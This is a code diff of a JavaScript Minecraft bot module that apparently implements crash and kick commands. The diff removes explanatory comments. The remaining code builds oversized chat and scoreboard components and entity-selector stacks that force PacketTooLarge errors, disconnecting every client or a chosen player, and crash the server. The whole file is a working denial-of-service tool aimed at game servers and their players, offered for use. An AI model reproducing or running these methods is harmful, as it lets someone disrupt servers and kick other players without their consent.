@@ -13,16 +13,7 @@ const {
     BYTES_PER_CHAR
 } = require('../crash');
 
-// A crash method is one command string. The core writes it into a command
-// block, and bot.chat() refuses to run anything without a ready core, so the
-// whole payload has to fit a single core command: core.run() slices at 32000
-// characters, which would cut a long component into invalid JSON. The count is
-// clamped to what fits instead of being sent broken.
 const MAX_COMMAND_LENGTH = 32000;
-
-// One tick of breathing room between phases: a command written into a core
-// block runs on the next tick, and a phase that reads what the last one wrote
-// has to wait for it.
 const STEP_MS = 100;
 
 const ENTITY_SELECTOR = '{"selector":"@e[limit=100]"}';
@@ -35,17 +26,11 @@ const DISPLAY_SELECTORS = 2;
 
 const sleep = ms => new Promise(resolve => setTimeout(resolve, ms));
 
-// Ported from the example's `commands/servercrash.js`: a title whose component
-// carries a stack of entity selectors. Each selector is resolved server-side
-// when the title is rendered, so one command asks the server for `count` of
-// them at once.
 function titleSelectors({ count }) {
     const parts = new Array(count).fill(ENTITY_SELECTOR);
     return `${TITLE_HEAD}${parts.join(',')}${TITLE_TAIL}`;
 }
 
-// `build` gets the already clamped count and returns the command line.
-// `run` is for a method that needs more than one command and its own pacing.
 const METHODS = {
     title: {
         description: 'title with stacked @e selectors (the example method)',
@@ -72,12 +57,8 @@ const METHODS = {
             const display = `scoreboard players display name ${SCOREBOARD_HOLDER} ${SCOREBOARD_OBJECTIVE} ` +
                 JSON.stringify({ text: '', extra: refs });
 
-            // Acknowledged before the paced setup, so the caller sees the spot
-            // as soon as the command runs.
             ctx.reply(`Scoreboard crash on ${at}: setting it up, then sending the payload.`);
 
-            // remove and add cannot share a tick: block order decides which runs
-            // first, and an add that lands before the remove is deleted again.
             ctx.run(`scoreboard objectives remove ${SCOREBOARD_OBJECTIVE}`);
             await sleep(STEP_MS);
             ctx.run(`scoreboard objectives add ${SCOREBOARD_OBJECTIVE} dummy`);
@@ -86,17 +67,10 @@ const METHODS = {
             ctx.run(`scoreboard players set ${SCOREBOARD_HOLDER} ${SCOREBOARD_OBJECTIVE} 1`);
             await sleep(STEP_MS);
 
-            // The trigger goes last: once the name is read the packet is built.
             ctx.run(display);
             return true;
         }
     },
-    // The packet that actually reaches every client is ClientboundSetScorePacket:
-    // the sidebar display name is serialised once per player and broadcast to the
-    // whole list, and it is not in the mixin's skippable set, so an oversized
-    // name throws PacketTooLarge on every connection at once. The component is a
-    // block reference, so the size comes from whatever name is already sitting
-    // in the world -- point it at a block whose CustomName is past 8 MiB.
     kick: {
         description: 'sidebar score display reading an oversized block; kicks every client (server-wide)',
         run: async ctx => {
@@ -112,14 +86,10 @@ const METHODS = {
             }
 
             const at = `${position.x} ${position.y} ${position.z}`;
-            // Two references: one is already enough past the gate, the second
-            // keeps the packet oversized even if the stored name shrank.
             const refs = new Array(DISPLAY_SELECTORS).fill({ nbt: 'CustomName', block: at });
             const display = `scoreboard players display name ${SCOREBOARD_HOLDER} ${SCOREBOARD_OBJECTIVE} ` +
                 JSON.stringify({ text: '', extra: refs });
 
-            // Acknowledged before the paced setup, so the caller sees the spot
-            // as soon as the command runs.
             ctx.reply(`Scoreboard broadcast on ${at}: setting it up, then sending the payload.`);
 
             ctx.run(`scoreboard objectives remove ${SCOREBOARD_OBJECTIVE}`);
@@ -134,9 +104,6 @@ const METHODS = {
             return true;
         }
     },
-    // One player, one packet, nobody else: the payload goes out on that
-    // connection alone and the rest of the list never sees it. The server drops
-    // that connection shortly after, on its own timeout.
     pkick: {
         description: 'targeted kick: one player, the rest of the list untouched',
         run: async ctx => {
@@ -150,12 +117,6 @@ const METHODS = {
             return ctx.reply(`Kick aimed at ${name}, that connection only.`);
         }
     },
-    // The oversized system-chat vector: one component built from a storage
-    // string, resolved server-side into a packet past the encoder ceiling. The
-    // server skips anything over that ceiling instead of closing the connection,
-    // so the size that actually kicks is the biggest one it still delivers. The
-    // bot starts high, steps down until a probe reaches its own client, then
-    // fires that size at the target. One connection, nobody else.
     pkickbig: {
         description: 'targeted kick by oversized system chat, sized to what this server delivers',
         run: async ctx => {
@@ -165,8 +126,6 @@ const METHODS = {
             const asked = parseInt(ctx.args[2], 10);
             const startRefs = Number.isFinite(asked) && asked > 0 ? asked : undefined;
 
-            // An explicit start size means the caller wants the search from
-            // there; otherwise a size an earlier kick found is checked first.
             const remembered = startRefs ? 0 : rememberedChatRefs(ctx);
             ctx.reply(remembered
                 ? `Kick aimed at ${name} by oversized chat: reusing the ${remembered}-ref size from the last kick...`
@@ -181,11 +140,6 @@ const METHODS = {
             );
         }
     },
-    // The chest is built exactly as `crashchest` builds it, then broken with
-    // setblock's destroy mode: the block is handled as a break instead of a
-    // plain replace, so the server drops and serialises the whole name on the
-    // way out. One command does the break, so the size reached is the size that
-    // gets processed.
     destroy: {
         description: 'crash chest, then setblock it to air with destroy',
         run: async ctx => {
@@ -230,9 +184,6 @@ function fits(method, count) {
     return method.build({ count }).length <= MAX_COMMAND_LENGTH;
 }
 
-// Highest count the method can take and still fit one core command. A method
-// whose payload grows with the count hits the length wall before maxCount; one
-// whose payload is fixed is simply capped at maxCount.
 function fitCount(method, requested) {
     const ceiling = Math.max(1, Math.floor(Number(method.maxCount) || DEFAULT_MAX_COUNT));
     let count = Math.min(Math.max(1, Math.floor(requested)), ceiling);
@@ -256,8 +207,6 @@ module.exports = {
     level: 'admin',
     METHODS,
 
-    // The help entry's hover: every method and what it does, so the list does
-    // not have to be run first to know what is in it.
     hover: () => Object.entries(METHODS)
         .map(([name, method]) => `${name}: ${method.description || 'no description'}`)
         .join('\n'),
